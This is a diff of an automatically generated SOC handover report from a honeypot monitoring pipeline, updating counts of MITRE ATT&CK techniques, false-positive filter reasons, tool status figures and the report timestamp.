@@ -1570,29 +1342,27 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 | TTP ID | Count |
 |---|---|
-| [T1592](https://attack.mitre.org/techniques/T1592) | 193 |
-| [T1078](https://attack.mitre.org/techniques/T1078) | 166 |
-| [T1021.004](https://attack.mitre.org/techniques/T1021/004) | 50 |
-| [T1105](https://attack.mitre.org/techniques/T1105) | 50 |
-| [T1083](https://attack.mitre.org/techniques/T1083) | 42 |
+| [T1592](https://attack.mitre.org/techniques/T1592) | 95 |
+| [T1078](https://attack.mitre.org/techniques/T1078) | 76 |
+| [T1105](https://attack.mitre.org/techniques/T1105) | 10 |
+| [T1021.004](https://attack.mitre.org/techniques/T1021/004) | 8 |
+| [T1110.001](https://attack.mitre.org/techniques/T1110/001) | 7 |
 
 ---
 
-## 🔕 False Positive Summary (53 filtered)
+## 🔕 False Positive Summary (62 filtered)
 
 | Reason | Count |
 |---|---|
-| AbuseIPDB score 0 below threshold 25 | 19 |
-| AbuseIPDB score 15 below threshold 25 | 1 |
-| AbuseIPDB score 16 below threshold 25 | 1 |
-| AbuseIPDB score 17 below threshold 25 | 1 |
-| AbuseIPDB score 19 below threshold 25 | 2 |
-| AbuseIPDB score 2 below threshold 25 | 2 |
+| AbuseIPDB score 0 below threshold 25 | 27 |
+| AbuseIPDB score 15 below threshold 25 | 7 |
+| AbuseIPDB score 19 below threshold 25 | 3 |
 | AbuseIPDB score 22 below threshold 25 | 2 |
-| AbuseIPDB score 23 below threshold 25 | 4 |
-| AbuseIPDB score 24 below threshold 25 | 3 |
+| AbuseIPDB score 23 below threshold 25 | 3 |
+| AbuseIPDB score 24 below threshold 25 | 4 |
+| AbuseIPDB score 4 below threshold 25 | 3 |
 | AbuseIPDB score 5 below threshold 25 | 1 |
-| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 17 |
+| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 12 |
 
 > FP threshold: AbuseIPDB score < 25. Known scanner ISPs auto-filtered.
 
@@ -1603,19 +1373,19 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 | Tool | Role | Status |
 |---|---|---|
 | Tool 05  | Network Monitor (port 2222) | ✅ HEALTHY |
-| Tool 26  | Incident Timeline Generator | ✅ 310 cases |
-| Tool 34  | Credential Extractor        | ✅ 2510 attempts |
-| Tool 35  | SSH Fingerprint Aggregator  | ✅ 33 fingerprints |
-| Tool 36  | Command Clustering          | ✅ 57 clusters |
-| Tool 27  | Threat Intel Feeder         | ✅ 192 IPs enriched |
-| Tool 29  | False Positive Tracker      | ✅ 53 filtered (17.1%) |
+| Tool 26  | Incident Timeline Generator | ✅ 224 cases |
+| Tool 34  | Credential Extractor        | ✅ 396 attempts |
+| Tool 35  | SSH Fingerprint Aggregator  | ✅ 29 fingerprints |
+| Tool 36  | Command Clustering          | ✅ 14 clusters |
+| Tool 27  | Threat Intel Feeder         | ✅ 149 IPs enriched |
+| Tool 29  | False Positive Tracker      | ✅ 62 filtered (27.7%) |
 | Tool 30  | Metric Exporter             | ✅ stats.json written |
-| Tool 30b | ASN Clustering              | ✅ 98 ASNs |
+| Tool 30b | ASN Clustering              | ✅ 70 ASNs |
 | Tool 31  | Malware Analyzer            | ✅ 49 files |
 | Tool 33  | YARA Classifier             | ✅ 39 classified |
 | Tool 28  | SOC Handover Report         | ✅ This report (v2.2) |
 
-> **Report grouping:** 158 priority case(s) shown individually · 96 recon entry/entries in table (2 group(s) consolidating 5 session(s)).
+> **Report grouping:** 69 priority case(s) shown individually · 86 recon entry/entries in table (7 group(s) consolidating 14 session(s)).
 
 ---
 
@@ -1650,4 +1420,4 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 _Generated by THIR · Tool 28 v2.3 · SOC Handover Report Generator_  
 _Pipeline: `Aegispub/thir-ha · Oracle Cloud HA_  
-_Report time: 2026-12-03T14:05:42Z_
+_Report time: 2026-12-04T12:00:13Z_
